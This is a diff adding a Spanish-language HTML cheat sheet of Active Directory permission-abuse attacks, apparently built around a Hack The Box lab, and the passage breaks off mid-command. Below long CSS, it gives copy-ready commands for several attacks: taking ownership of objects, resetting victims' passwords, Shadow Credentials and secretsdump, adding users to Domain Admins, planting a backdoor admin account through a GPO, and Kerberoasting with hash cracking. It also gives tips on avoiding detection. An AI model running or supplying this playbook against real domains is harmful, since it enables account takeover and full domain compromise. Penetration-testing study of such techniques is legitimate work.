@@ -1,0 +1,1411 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AD Permissions — Attack Reference</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Orbitron:wght@700;900&display=swap');
+
+  :root {
+    --bg: #060a0f;
+    --bg2: #0b1118;
+    --bg3: #0f1820;
+    --green: #00ff88;
+    --cyan: #00e5ff;
+    --red: #ff3860;
+    --orange: #ff9500;
+    --yellow: #ffd600;
+    --purple: #bf5af2;
+    --dim: #1a2535;
+    --border: #1e3040;
+    --text: #c8d8e8;
+    --muted: #4a6070;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 15px;
+    line-height: 1.6;
+    overflow-x: hidden;
+  }
+
+  /* scanline overlay */
+  body::before {
+    content: '';
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,136,0.015) 2px,
+      rgba(0,255,136,0.015) 4px
+    );
+    pointer-events: none;
+    z-index: 9999;
+  }
+
+  header {
+    padding: 48px 40px 32px;
+    border-bottom: 1px solid var(--border);
+    position: relative;
+    overflow: hidden;
+  }
+
+  header::after {
+    content: '';
+    position: absolute;
+    bottom: 0; left: 0; right: 0;
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--green), transparent);
+  }
+
+  .header-grid {
+    display: flex;
+    align-items: flex-end;
+    gap: 24px;
+    flex-wrap: wrap;
+  }
+
+  .logo-block h1 {
+    font-family: 'Orbitron', monospace;
+    font-size: 2.4rem;
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 30px rgba(0,255,136,0.4);
+    letter-spacing: 2px;
+    line-height: 1;
+  }
+
+  .logo-block p {
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--cyan);
+    font-size: 0.85rem;
+    margin-top: 6px;
+    letter-spacing: 3px;
+    opacity: 0.7;
+  }
+
+  .header-stats {
+    margin-left: auto;
+    display: flex;
+    gap: 32px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+  }
+
+  .stat { text-align: center; }
+  .stat-num { font-size: 1.8rem; color: var(--orange); display: block; line-height: 1; }
+  .stat-label { color: var(--muted); letter-spacing: 2px; }
+
+  /* nav pills */
+  .nav-bar {
+    display: flex;
+    gap: 8px;
+    padding: 16px 40px;
+    background: var(--bg2);
+    border-bottom: 1px solid var(--border);
+    flex-wrap: wrap;
+    position: sticky;
+    top: 0;
+    z-index: 100;
+  }
+
+  .nav-pill {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    padding: 5px 14px;
+    border: 1px solid var(--border);
+    border-radius: 2px;
+    color: var(--muted);
+    cursor: pointer;
+    transition: all 0.2s;
+    letter-spacing: 1px;
+    background: transparent;
+    text-decoration: none;
+  }
+
+  .nav-pill:hover, .nav-pill.active {
+    border-color: var(--green);
+    color: var(--green);
+    background: rgba(0,255,136,0.05);
+    box-shadow: 0 0 12px rgba(0,255,136,0.1);
+  }
+
+  main { padding: 40px; max-width: 1400px; margin: 0 auto; }
+
+  /* section */
+  .section {
+    margin-bottom: 64px;
+    opacity: 0;
+    transform: translateY(20px);
+    animation: fadeIn 0.5s forwards;
+  }
+
+  @keyframes fadeIn {
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  .section:nth-child(1) { animation-delay: 0.1s; }
+  .section:nth-child(2) { animation-delay: 0.2s; }
+  .section:nth-child(3) { animation-delay: 0.3s; }
+  .section:nth-child(4) { animation-delay: 0.4s; }
+  .section:nth-child(5) { animation-delay: 0.5s; }
+  .section:nth-child(6) { animation-delay: 0.6s; }
+  .section:nth-child(7) { animation-delay: 0.7s; }
+  .section:nth-child(8) { animation-delay: 0.8s; }
+
+  .section-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    margin-bottom: 24px;
+    padding-bottom: 12px;
+    border-bottom: 1px solid var(--border);
+    position: relative;
+  }
+
+  .section-header::after {
+    content: '';
+    position: absolute;
+    bottom: -1px; left: 0;
+    width: 60px; height: 1px;
+    background: var(--green);
+  }
+
+  .section-id {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    color: var(--muted);
+    letter-spacing: 3px;
+  }
+
+  .section-title {
+    font-family: 'Orbitron', monospace;
+    font-size: 1rem;
+    font-weight: 700;
+    letter-spacing: 2px;
+  }
+
+  .severity {
+    margin-left: auto;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    padding: 3px 10px;
+    border-radius: 2px;
+    letter-spacing: 2px;
+  }
+
+  .sev-critical { background: rgba(255,56,96,0.15); color: var(--red); border: 1px solid rgba(255,56,96,0.3); }
+  .sev-high { background: rgba(255,149,0,0.15); color: var(--orange); border: 1px solid rgba(255,149,0,0.3); }
+  .sev-medium { background: rgba(255,214,0,0.15); color: var(--yellow); border: 1px solid rgba(255,214,0,0.3); }
+
+  /* permission card */
+  .perm-card {
+    background: var(--bg2);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    margin-bottom: 20px;
+    overflow: hidden;
+    transition: border-color 0.2s, box-shadow 0.2s;
+  }
+
+  .perm-card:hover {
+    border-color: rgba(0,229,255,0.3);
+    box-shadow: 0 0 20px rgba(0,229,255,0.05);
+  }
+
+  .perm-card-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    padding: 16px 20px;
+    background: var(--bg3);
+    border-bottom: 1px solid var(--border);
+    cursor: pointer;
+    user-select: none;
+  }
+
+  .perm-name {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1rem;
+    color: var(--cyan);
+    text-shadow: 0 0 15px rgba(0,229,255,0.3);
+  }
+
+  .perm-target {
+    font-size: 0.8rem;
+    color: var(--muted);
+    margin-left: 4px;
+  }
+
+  .perm-badge {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.6rem;
+    padding: 2px 8px;
+    border-radius: 2px;
+    letter-spacing: 1px;
+  }
+
+  .badge-red { background: rgba(255,56,96,0.2); color: var(--red); border: 1px solid rgba(255,56,96,0.4); }
+  .badge-orange { background: rgba(255,149,0,0.2); color: var(--orange); border: 1px solid rgba(255,149,0,0.4); }
+  .badge-yellow { background: rgba(255,214,0,0.2); color: var(--yellow); border: 1px solid rgba(255,214,0,0.4); }
+  .badge-green { background: rgba(0,255,136,0.15); color: var(--green); border: 1px solid rgba(0,255,136,0.4); }
+  .badge-purple { background: rgba(191,90,242,0.15); color: var(--purple); border: 1px solid rgba(191,90,242,0.4); }
+
+  .expand-icon {
+    margin-left: auto;
+    color: var(--muted);
+    font-size: 1rem;
+    transition: transform 0.3s;
+    font-family: monospace;
+  }
+
+  .perm-body {
+    padding: 20px;
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 20px;
+  }
+
+  @media (max-width: 900px) {
+    .perm-body { grid-template-columns: 1fr; }
+    main { padding: 20px; }
+    header { padding: 24px 20px; }
+    .nav-bar { padding: 12px 20px; }
+  }
+
+  .info-block { display: flex; flex-direction: column; gap: 12px; }
+
+  .info-row { display: flex; flex-direction: column; gap: 4px; }
+
+  .info-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    color: var(--muted);
+    letter-spacing: 2px;
+    text-transform: uppercase;
+  }
+
+  .info-val {
+    font-size: 0.9rem;
+    color: var(--text);
+    line-height: 1.5;
+  }
+
+  .attack-chain {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+    flex-wrap: wrap;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+  }
+
+  .chain-step {
+    padding: 3px 10px;
+    background: var(--dim);
+    border: 1px solid var(--border);
+    border-radius: 2px;
+    color: var(--text);
+  }
+
+  .chain-arrow { color: var(--green); font-size: 1rem; }
+
+  .chain-final {
+    padding: 3px 10px;
+    background: rgba(255,56,96,0.1);
+    border: 1px solid rgba(255,56,96,0.3);
+    border-radius: 2px;
+    color: var(--red);
+  }
+
+  /* code blocks */
+  .code-block {
+    grid-column: 1 / -1;
+    background: #020508;
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    overflow: hidden;
+  }
+
+  .code-header {
+    display: flex;
+    align-items: center;
+    padding: 8px 16px;
+    background: var(--dim);
+    border-bottom: 1px solid var(--border);
+    gap: 12px;
+  }
+
+  .code-dot {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+  }
+  .dot-red { background: #ff5f57; }
+  .dot-yellow { background: #febc2e; }
+  .dot-green { background: #28c840; }
+
+  .code-title {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--muted);
+    letter-spacing: 2px;
+    margin-left: 4px;
+  }
+
+  .code-copy {
+    margin-left: auto;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.65rem;
+    color: var(--muted);
+    cursor: pointer;
+    padding: 2px 8px;
+    border: 1px solid var(--border);
+    border-radius: 2px;
+    background: transparent;
+    transition: all 0.2s;
+  }
+
+  .code-copy:hover { color: var(--green); border-color: var(--green); }
+
+  pre {
+    padding: 16px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.8rem;
+    line-height: 1.8;
+    overflow-x: auto;
+    color: #a8c0d0;
+  }
+
+  .c-comment { color: #3a5060; }
+  .c-cmd { color: var(--green); }
+  .c-flag { color: var(--cyan); }
+  .c-val { color: var(--orange); }
+  .c-step { color: var(--yellow); }
+  .c-warn { color: var(--red); }
+  .c-purple { color: var(--purple); }
+
+  /* steps list */
+  .steps-list {
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+  }
+
+  .step-item {
+    display: flex;
+    gap: 12px;
+    align-items: flex-start;
+  }
+
+  .step-num {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--green);
+    background: rgba(0,255,136,0.1);
+    border: 1px solid rgba(0,255,136,0.3);
+    border-radius: 2px;
+    min-width: 26px;
+    height: 22px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin-top: 2px;
+    flex-shrink: 0;
+  }
+
+  .step-text { font-size: 0.88rem; color: var(--text); }
+  .step-text strong { color: var(--cyan); }
+
+  /* tools list */
+  .tools-row {
+    display: flex;
+    gap: 8px;
+    flex-wrap: wrap;
+  }
+
+  .tool-tag {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    padding: 3px 10px;
+    background: rgba(191,90,242,0.1);
+    border: 1px solid rgba(191,90,242,0.3);
+    border-radius: 2px;
+    color: var(--purple);
+  }
+
+  /* divider */
+  .divider {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--border), transparent);
+    margin: 48px 0;
+  }
+
+  /* tip box */
+  .tip-box {
+    background: rgba(0,255,136,0.05);
+    border: 1px solid rgba(0,255,136,0.2);
+    border-left: 3px solid var(--green);
+    padding: 14px 18px;
+    border-radius: 2px;
+    font-size: 0.88rem;
+    grid-column: 1 / -1;
+    display: flex;
+    gap: 10px;
+    align-items: flex-start;
+  }
+
+  .tip-icon { color: var(--green); font-size: 1rem; flex-shrink: 0; margin-top: 1px; }
+  .tip-text { color: var(--text); line-height: 1.6; }
+  .tip-text strong { color: var(--green); }
+
+  .warn-box {
+    background: rgba(255,56,96,0.05);
+    border: 1px solid rgba(255,56,96,0.2);
+    border-left: 3px solid var(--red);
+    padding: 14px 18px;
+    border-radius: 2px;
+    font-size: 0.88rem;
+    grid-column: 1 / -1;
+    display: flex;
+    gap: 10px;
+  }
+
+  .warn-icon { color: var(--red); flex-shrink: 0; }
+  .warn-text { color: var(--text); line-height: 1.6; }
+  .warn-text strong { color: var(--red); }
+
+  /* collapsible */
+  .collapsible-body { display: none; }
+  .collapsible-body.open { display: grid; }
+  .expand-icon.open { transform: rotate(90deg); }
+
+  footer {
+    text-align: center;
+    padding: 32px;
+    border-top: 1px solid var(--border);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--muted);
+    letter-spacing: 2px;
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="header-grid">
+    <div class="logo-block">
+      <h1>AD PERMS</h1>
+      <p>// ACTIVE DIRECTORY ATTACK REFERENCE v2.0</p>
+    </div>
+    <div class="header-stats">
+      <div class="stat">
+        <span class="stat-num">18</span>
+        <span class="stat-label">PERMISOS</span>
+      </div>
+      <div class="stat">
+        <span class="stat-num">8</span>
+        <span class="stat-label">CATEGORÍAS</span>
+      </div>
+      <div class="stat">
+        <span class="stat-num">40+</span>
+        <span class="stat-label">COMANDOS</span>
+      </div>
+    </div>
+  </div>
+</header>
+
+<nav class="nav-bar">
+  <a href="#ownership" class="nav-pill">OWNERSHIP</a>
+  <a href="#generic" class="nav-pill">GENERIC RIGHTS</a>
+  <a href="#password" class="nav-pill">PASSWORDS</a>
+  <a href="#kerberos" class="nav-pill">KERBEROS</a>
+  <a href="#delegation" class="nav-pill">DELEGATION</a>
+  <a href="#dacl" class="nav-pill">DACL</a>
+  <a href="#lateral" class="nav-pill">LATERAL MOVEMENT</a>
+  <a href="#domain" class="nav-pill">DOMAIN</a>
+</nav>
+
+<main>
+
+<!-- ═══════════════════════════════════════════════════ OWNERSHIP -->
+<div class="section" id="ownership">
+  <div class="section-header">
+    <span class="section-id">SEC-01</span>
+    <span class="section-title" style="color:var(--red)">OWNERSHIP / WRITEOWNER</span>
+    <span class="severity sev-critical">CRITICAL</span>
+  </div>
+
+  <!-- WriteOwner -->
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">WriteOwner</span>
+      <span class="perm-target">— sobre cualquier objeto AD</span>
+      <span class="perm-badge badge-red">CRÍTICO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body open">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Puedes cambiar el propietario (owner) del objeto. El propietario tiene implícitamente WriteDACL, lo que significa control total sobre los permisos del objeto.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Cadena de ataque</span>
+          <div class="attack-chain">
+            <span class="chain-step">WriteOwner</span>
+            <span class="chain-arrow">→</span>
+            <span class="chain-step">Set Owner = TU USER</span>
+            <span class="chain-arrow">→</span>
+            <span class="chain-step">WriteDACL</span>
+            <span class="chain-arrow">→</span>
+            <span class="chain-step">GenericAll</span>
+            <span class="chain-arrow">→</span>
+            <span class="chain-final">PWN</span>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">impacket-owneredit</span>
+            <span class="tool-tag">dacledit.py</span>
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">PowerView</span>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Pasos a seguir</span>
+          <div class="steps-list">
+            <div class="step-item"><span class="step-num">01</span><span class="step-text">Verificar en BH: <strong>Outbound Object Control → WriteOwner</strong></span></div>
+            <div class="step-item"><span class="step-num">02</span><span class="step-text">Usar <strong>owneredit.py</strong> para cambiar el owner al usuario controlado</span></div>
+            <div class="step-item"><span class="step-num">03</span><span class="step-text">Usar <strong>dacledit.py</strong> para darte FullControl/WriteDACL</span></div>
+            <div class="step-item"><span class="step-num">04</span><span class="step-text">Explotar el nuevo permiso (AddMember, ForceChangePassword, etc.)</span></div>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">WRITEOWNER EXPLOIT — PASO A PASO</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── PASO 1: Tomar ownership del grupo/objeto objetivo ──────────────────</span>
+<span class="c-cmd">owneredit.py</span> <span class="c-flag">-action write</span> <span class="c-flag">-new-owner</span> <span class="c-val">'judith.mader'</span> <span class="c-flag">-target</span> <span class="c-val">'MANAGEMENT'</span> \
+    <span class="c-val">'certified.htb/judith.mader:judith09'</span> <span class="c-flag">-dc-ip</span> <span class="c-val">10.129.231.186</span>
+
+<span class="c-comment"># ── PASO 2: Con ownership, darte FullControl (WriteDACL) ───────────────</span>
+<span class="c-cmd">dacledit.py</span> <span class="c-flag">-action write</span> <span class="c-flag">-rights FullControl</span> \
+    <span class="c-flag">-principal</span> <span class="c-val">'judith.mader'</span> <span class="c-flag">-target</span> <span class="c-val">'MANAGEMENT'</span> \
+    <span class="c-val">'certified.htb/judith.mader:judith09'</span> <span class="c-flag">-dc-ip</span> <span class="c-val">10.129.231.186</span>
+
+<span class="c-comment"># ── PASO 3a: Si el target es un GRUPO → añadirte como miembro ──────────</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">judith.mader</span> <span class="c-flag">-p</span> <span class="c-val">'judith09'</span> \
+    <span class="c-flag">--host</span> <span class="c-val">10.129.231.186</span> add groupMember <span class="c-val">MANAGEMENT judith.mader</span>
+
+<span class="c-comment"># ── PASO 3b: Si el target es un USUARIO → cambiar contraseña ──────────</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">judith.mader</span> <span class="c-flag">-p</span> <span class="c-val">'judith09'</span> \
+    <span class="c-flag">--host</span> <span class="c-val">10.129.231.186</span> set password <span class="c-val">targetUser 'NewPass123!'</span>
+
+<span class="c-comment"># ── VERIFICAR con PowerView (desde Windows) ──────────────────────────</span>
+<span class="c-purple">Get-ObjectAcl</span> <span class="c-flag">-SamAccountName</span> <span class="c-val">MANAGEMENT</span> <span class="c-flag">-ResolveGUIDs</span> | <span class="c-purple">Where-Object</span> {<span class="c-val">$_.IdentityReference</span> <span class="c-flag">-match</span> <span class="c-val">"judith"</span>}</pre>
+      </div>
+      <div class="tip-box" style="grid-column:1/-1">
+        <span class="tip-icon">⚡</span>
+        <span class="tip-text"><strong>TU CASO:</strong> judith.mader tiene WriteOwner sobre MANAGEMENT. Ejecuta los pasos 1→2→3a para añadirte al grupo. Luego investiga qué privilegios tiene MANAGEMENT sobre otros objetos.</span>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ GENERIC -->
+<div class="section" id="generic">
+  <div class="section-header">
+    <span class="section-id">SEC-02</span>
+    <span class="section-title" style="color:var(--orange)">GENERIC RIGHTS</span>
+    <span class="severity sev-critical">CRITICAL</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">GenericAll</span>
+      <span class="perm-target">— sobre cualquier objeto</span>
+      <span class="perm-badge badge-red">MÁXIMO CONTROL</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body open">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Control absoluto sobre el objeto. Equivale a ser propietario. Puedes hacer cualquier cosa: cambiar contraseña, añadir al grupo, modificar atributos, crear Shadow Credentials, etc.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Ataques según objeto</span>
+          <div class="steps-list">
+            <div class="step-item"><span class="step-num" style="color:var(--red);border-color:rgba(255,56,96,0.4);background:rgba(255,56,96,0.1)">USR</span><span class="step-text">ForceChangePassword, Shadow Credentials, Targeted Kerberoast</span></div>
+            <div class="step-item"><span class="step-num" style="color:var(--orange);border-color:rgba(255,149,0,0.4);background:rgba(255,149,0,0.1)">GRP</span><span class="step-text">AddMember → heredar privilegios del grupo</span></div>
+            <div class="step-item"><span class="step-num" style="color:var(--cyan);border-color:rgba(0,229,255,0.4);background:rgba(0,229,255,0.1)">CPU</span><span class="step-text">RBCD, Shadow Credentials, tomar control del equipo</span></div>
+            <div class="step-item"><span class="step-num" style="color:var(--purple);border-color:rgba(191,90,242,0.4);background:rgba(191,90,242,0.1)">GPO</span><span class="step-text">Crear scheduled task → ejecutar código en todos los equipos afectados</span></div>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">net rpc</span>
+            <span class="tool-tag">pywhisker</span>
+            <span class="tool-tag">pygpoabuse</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">GENERICALL — TODOS LOS CASOS</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ══ CASO 1: GenericAll sobre USUARIO ══════════════════════════════════</span>
+
+<span class="c-step">## Opción A: Cambiar contraseña directamente</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">attacker</span> <span class="c-flag">-p</span> <span class="c-val">'pass'</span> <span class="c-flag">--host</span> <span class="c-val">DC_IP</span> \
+    set password <span class="c-val">victimUser 'Hacked123!'</span>
+
+<span class="c-step">## Opción B: Shadow Credentials (más silencioso, no cambia contraseña)</span>
+<span class="c-cmd">pywhisker.py</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">attacker</span> <span class="c-flag">-p</span> <span class="c-val">'pass'</span> \
+    <span class="c-flag">--target</span> <span class="c-val">victimUser</span> <span class="c-flag">--action add</span>
+<span class="c-comment"># → genera certificado .pfx → obtén TGT con PKINIT</span>
+<span class="c-cmd">gettgtpkinit.py</span> <span class="c-flag">-cert-pfx</span> <span class="c-val">output.pfx</span> <span class="c-val">certified.htb/victimUser</span> <span class="c-val">victim.ccache</span>
+<span class="c-cmd">export</span> <span class="c-val">KRB5CCNAME=victim.ccache</span>
+<span class="c-cmd">secretsdump.py</span> <span class="c-flag">-k -no-pass</span> <span class="c-val">certified.htb/victimUser@DC</span>
+
+<span class="c-comment"># ══ CASO 2: GenericAll sobre GRUPO ════════════════════════════════════</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">attacker</span> <span class="c-flag">-p</span> <span class="c-val">'pass'</span> <span class="c-flag">--host</span> <span class="c-val">DC_IP</span> \
+    add groupMember <span class="c-val">"Domain Admins" attacker</span>
+
+<span class="c-comment"># ══ CASO 3: GenericAll sobre GPO ══════════════════════════════════════</span>
+<span class="c-cmd">pygpoabuse</span> <span class="c-flag">-gpo</span> <span class="c-val">"{GPO-GUID}"</span> <span class="c-flag">-command</span> <span class="c-val">"net user hacker P@ss123! /add && net localgroup administrators hacker /add"</span> \
+    <span class="c-flag">-user</span> <span class="c-val">attacker</span> <span class="c-flag">-password</span> <span class="c-val">pass</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">GenericWrite</span>
+      <span class="perm-target">— sobre usuario o equipo</span>
+      <span class="perm-badge badge-orange">ALTO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Puedes escribir atributos no protegidos del objeto. No puedes cambiar contraseña directamente, pero sí añadir SPN (para Kerberoast) o Shadow Credentials (msDS-KeyCredentialLink).</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Ataques principales</span>
+          <div class="steps-list">
+            <div class="step-item"><span class="step-num">01</span><span class="step-text">Añadir SPN falso al usuario → <strong>Targeted Kerberoast</strong> → crackear hash</span></div>
+            <div class="step-item"><span class="step-num">02</span><span class="step-text">Shadow Credentials sobre el objeto → obtener TGT con PKINIT</span></div>
+            <div class="step-item"><span class="step-num">03</span><span class="step-text">Si es equipo → RBCD (Resource-Based Constrained Delegation)</span></div>
+          </div>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">targetedKerberoast.py</span>
+            <span class="tool-tag">pywhisker</span>
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">rbcd.py</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">GENERICWRITE EXPLOIT</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ══ Targeted Kerberoast ═══════════════════════════════════════════════</span>
+<span class="c-step">## 1. Añadir SPN al usuario objetivo (GenericWrite lo permite)</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">attacker</span> <span class="c-flag">-p</span> <span class="c-val">'pass'</span> <span class="c-flag">--host</span> <span class="c-val">DC_IP</span> \
+    set object <span class="c-val">victimUser servicePrincipalName</span> <span class="c-flag">-v</span> <span class="c-val">"fake/attack.certified.htb"</span>
+
+<span class="c-step">## 2. Solicitar TGS y obtener hash Kerberos</span>
+<span class="c-cmd">GetUserSPNs.py</span> <span class="c-flag">-request</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP certified.htb/attacker:pass</span> \
+    <span class="c-flag">-outputfile</span> <span class="c-val">hashes.kerberoast</span>
+
+<span class="c-step">## 3. Crackear el hash</span>
+<span class="c-cmd">hashcat</span> <span class="c-flag">-m 13100</span> <span class="c-val">hashes.kerberoast</span> <span class="c-val">/usr/share/wordlists/rockyou.txt</span>
+
+<span class="c-comment"># ══ Shadow Credentials (sin cambiar contraseña) ═══════════════════════</span>
+<span class="c-cmd">pywhisker.py</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">attacker</span> <span class="c-flag">-p</span> <span class="c-val">'pass'</span> \
+    <span class="c-flag">--target</span> <span class="c-val">victimUser</span> <span class="c-flag">--action add</span> <span class="c-flag">--filename</span> <span class="c-val">victim_cert</span>
+<span class="c-comment"># Guarda víctima.pfx + contraseña del cert</span>
+
+<span class="c-comment"># ══ RBCD sobre equipo (GenericWrite sobre MACHINE$) ═══════════════════</span>
+<span class="c-cmd">rbcd.py</span> <span class="c-flag">-delegate-from</span> <span class="c-val">ATTACKER$</span> <span class="c-flag">-delegate-to</span> <span class="c-val">VICTIM$</span> \
+    <span class="c-flag">-action write certified.htb/attacker:pass</span> <span class="c-flag">-dc-ip</span> <span class="c-val">DC_IP</span></pre>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════════════════════════════════════════ PASSWORDS -->
+<div class="section" id="password">
+  <div class="section-header">
+    <span class="section-id">SEC-03</span>
+    <span class="section-title" style="color:var(--yellow)">PASSWORD ATTACKS</span>
+    <span class="severity sev-high">HIGH</span>
+  </div>
+
+  <div class="perm-card">
+    <div class="perm-card-header" onclick="toggle(this)">
+      <span class="perm-name">ForceChangePassword</span>
+      <span class="perm-target">— sobre usuario</span>
+      <span class="perm-badge badge-orange">ALTO</span>
+      <span class="expand-icon">▶</span>
+    </div>
+    <div class="perm-body collapsible-body">
+      <div class="info-block">
+        <div class="info-row">
+          <span class="info-label">¿Qué significa?</span>
+          <span class="info-val">Puedes cambiar la contraseña del usuario sin conocer la actual. Ataque muy directo pero ruidoso (genera eventos de auditoría).</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">⚠ Detección</span>
+          <span class="info-val" style="color:var(--red)">Muy ruidoso. Genera evento 4723/4724 en el DC. Preferible usar Shadow Credentials si está disponible.</span>
+        </div>
+        <div class="info-row">
+          <span class="info-label">Herramientas</span>
+          <div class="tools-row">
+            <span class="tool-tag">bloodyAD</span>
+            <span class="tool-tag">rpcclient</span>
+            <span class="tool-tag">net rpc</span>
+            <span class="tool-tag">PowerView</span>
+          </div>
+        </div>
+      </div>
+      <div class="code-block" style="grid-column:1/-1">
+        <div class="code-header">
+          <span class="code-dot dot-red"></span><span class="code-dot dot-yellow"></span><span class="code-dot dot-green"></span>
+          <span class="code-title">FORCECHANGEPASSWORD</span>
+          <button class="code-copy" onclick="copyCode(this)">COPY</button>
+        </div>
+        <pre><span class="c-comment"># ── bloodyAD (recomendado) ─────────────────────────────────────────────</span>
+<span class="c-cmd">bloodyAD</span> <span class="c-flag">-d</span> <span class="c-val">certified.htb</span> <span class="c-flag">-u</span> <span class="c-val">judith.mader</span> <span class="c-flag">-p</span> <span class="c-val">'judith09'</span> \
+    <span class="c-flag">--host</span> <span class="c-val">10.129.231.186</span> set password <span class="c-val">targetUser 'NewPass123!'</span>
+
+<span class="c-comment"># ── rpcclient ─────────────────────────────────────────────────────────</span>
+<span class="c-cmd">rpcclient</span> <span class="c-flag">-U</span> <span class="c-val">'certified.htb/judith.mader%judith09'</span> <span class="c-val">10.129.231.186</span>
+<span class="c-step">rpcclient$></span> setuserinfo2 <span class="c-val">targetUser</span> 23 <span class="c-val">'NewPass123!'</span>
+
+<span class="c-comment"># ── net rpc ───────────────────────────────────────────────────────────</span>
+<span class="c-cmd">net rpc password</span> <span class="c-val">targetUser NewPass123!</span> <span class="c-flag">-U</span> <span class="c-val">certified.htb/judith.mader%judith09</span> \
